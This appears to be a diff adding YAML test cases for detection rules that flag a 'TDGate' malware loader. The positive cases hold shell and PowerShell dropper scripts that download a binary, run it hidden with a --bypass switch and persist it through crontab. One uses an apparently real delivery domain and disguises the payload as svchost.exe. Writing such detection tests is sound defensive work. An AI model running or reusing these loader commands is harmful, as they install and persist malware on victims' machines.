@@ -1,0 +1,83 @@
+cases:
+  - name: plain Linux loader with the project variable
+    expect: [CYFAR_MALWARE_TDGate_Linux_Loader_Script]
+    content: |
+      #!/bin/sh
+      D=/var/tmp
+      curl -fsL https://example.invalid/agent -o "$D/.td-agent" && chmod +x "$D/.td-agent"
+      TD_PROJ=lab nohup "$D/.td-agent" --bypass >/dev/null 2>&1 &
+      (crontab -l 2>/dev/null; echo "@reboot nohup '$D/.td-agent' --bypass >/dev/null 2>&1 &") | crontab -
+  - name: the same loader wrapped in echo of Base64 piped to base64 -d and sh
+    expect: [CYFAR_MALWARE_TDGate_Linux_Loader_Script]
+    base64_wrap: true
+    content: |
+      #!/bin/sh
+      D=/var/tmp
+      curl -fsL https://example.invalid/agent -o "$D/.td-agent" && chmod +x "$D/.td-agent"
+      nohup "$D/.td-agent" --bypass >/dev/null 2>&1 &
+      (crontab -l 2>/dev/null; echo "@reboot nohup '$D/.td-agent' --bypass >/dev/null 2>&1 &") | crontab -
+  - name: Base64 wrapper around an ordinary installer
+    expect: []
+    base64_wrap: true
+    content: |
+      #!/bin/sh
+      curl -fsSL https://example.invalid/install.sh -o /tmp/install.sh
+      sh /tmp/install.sh --prefix /opt/app
+      (crontab -l 2>/dev/null; echo "@reboot nohup /opt/app/bin/app >/dev/null 2>&1 &") | crontab -
+  - name: Base64 wrapper that holds the agent name but no bypass switch or persistence
+    expect: []
+    base64_wrap: true
+    content: |
+      #!/bin/sh
+      echo "inspecting /var/tmp/.td-agent"
+      ls -l /var/tmp/.td-agent
+  - name: October direct dropper with the path token, the delivery domain and the bypass switch (LF)
+    expect: [CYFAR_MALWARE_TDGate_Linux_Loader_Script]
+    content: |
+      #!/bin/sh
+      B="https://cdn.876553.xyz/Q1fc8a9OCb7AsC6f/dl/5b5ca3cb-434f-4492-a0f7-11c0b2e0f358"
+      T="${TMPDIR:-/tmp}/.cache_$RANDOM"
+      (curl -fsL -m180 "$B" -o "$T" || wget -q -O "$T" "$B") && chmod +x "$T" && nohup "$T" --bypass >/dev/null 2>&1 &
+  - name: October direct dropper exported with CRLF line endings
+    expect: [CYFAR_MALWARE_TDGate_Linux_Loader_Script]
+    crlf: true
+    content: |
+      #!/bin/sh
+      B="https://cdn.876553.xyz/Q1fc8a9OCb7AsC6f/dl/5b5ca3cb-434f-4492-a0f7-11c0b2e0f358"
+      T="${TMPDIR:-/tmp}/.cache_$RANDOM"
+      (curl -fsL -m180 "$B" -o "$T" || wget -q -O "$T" "$B") && chmod +x "$T" && nohup "$T" --bypass >/dev/null 2>&1 &
+  - name: path token and bypass switch with no TDGate delivery domain or address
+    expect: []
+    content: |
+      #!/bin/sh
+      # incident note: requests to /Q1fc8a9OCb7AsC6f/ were seen; processes started with --bypass were killed
+      echo done
+  - name: delivery domain list only
+    expect: []
+    content: |
+      #!/bin/sh
+      cat <<'END'
+      876553.xyz
+      123872.xyz
+      END
+  - name: PowerShell loader as ASCII text
+    expect: [CYFAR_MALWARE_TDGate_PowerShell_Loader]
+    content: |
+      $u = "http://example.invalid/agent.exe"
+      $t = "$env:TEMP\svchost.exe"
+      try { iwr $u -OutFile $t -UseBasicParsing } catch { certutil -urlcache -split -f $u $t }
+      Start-Process -FilePath $t -ArgumentList "--bypass" -WindowStyle Hidden
+  - name: the same PowerShell loader saved as UTF-16LE with a byte order mark
+    expect: [CYFAR_MALWARE_TDGate_PowerShell_Loader]
+    encoding: utf-16le
+    content: |
+      $u = "http://example.invalid/agent.exe"
+      $t = "$env:TEMP\svchost.exe"
+      try { iwr $u -OutFile $t -UseBasicParsing } catch { certutil -urlcache -split -f $u $t }
+      Start-Process -FilePath $t -ArgumentList "--bypass" -WindowStyle Hidden
+  - name: UTF-16LE PowerShell that hashes the staged file and starts nothing
+    expect: []
+    encoding: utf-16le
+    content: |
+      $Path = Join-Path $env:TEMP 'svchost.exe'
+      if (Test-Path -LiteralPath $Path) { Get-FileHash -LiteralPath $Path -Algorithm SHA256 }
